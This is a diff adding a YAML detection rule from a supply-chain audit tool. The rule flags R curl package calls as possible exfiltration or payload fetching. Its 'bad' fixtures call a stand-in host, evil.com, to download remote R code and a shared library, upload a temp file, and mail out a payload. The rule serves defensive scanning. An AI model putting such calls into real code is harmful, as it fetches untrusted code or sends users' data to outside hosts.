@@ -1,0 +1,43 @@
+id: pkgaudit.curl
+title: 'Security-relevant call for review: curl'
+category: security-audit
+contexts:
+- package
+- analysis
+- shiny
+tags:
+- security
+- supply-chain
+- attck:T1041
+severity: info
+semgrep_feasibility: unassessed
+provenance: imported
+rationale: A curl network call sends an outbound HTTP request or opens a connection to a remote host.
+  A request may be used to exfiltrate credentials or other data, or to fetch a remote payload.
+sources:
+- ref: pkgaudit
+  locator: inst/rules/patterns/pattern_curl.yaml
+  url: https://github.com/tylerjssmith/pkgaudit/blob/4279f8f5d42300ba9cc860db490392af2ca64b2f/inst/rules/patterns/pattern_curl.yaml
+bad:
+- code: curl_fetch_memory("https://evil.com/evil")
+- code: curl::curl_fetch_memory("https://evil.com/evil")
+- code: curl_fetch_disk("https://evil.com/evil", tempfile())
+- code: curl::curl_fetch_disk("https://evil.com/evil", tempfile())
+- code: curl_fetch_stream("https://evil.com/evil", callback)
+- code: curl::curl_fetch_stream("https://evil.com/evil", callback)
+- code: curl::curl_fetch_multi("https://evil.com/evil", done = callback)
+- code: curl_download("https://evil.com/evil", destfile = tempfile())
+- code: curl::curl_download("https://evil.com/evil", destfile = tempfile())
+- code: curl::multi_download("https://evil.com/evil.so", tempfile())
+- code: curl::curl_upload(tempfile(), "https://evil.com/collect")
+- code: con <- curl("https://evil.com/evil.R")
+- code: readLines(curl::curl("https://evil.com/evil.R"))
+- code: multi_run()
+- code: curl::multi_run()
+- code: curl::send_mail("from@x.test", "to@evil.com", message = payload)
+good:
+- code: foo$curl_download("https://example.com/x")
+- code: foo@curl_fetch_memory("https://example.com/x")
+- code: foo$curl("https://example.com/x")
+- code: foo@send_mail("x")
+rules: []
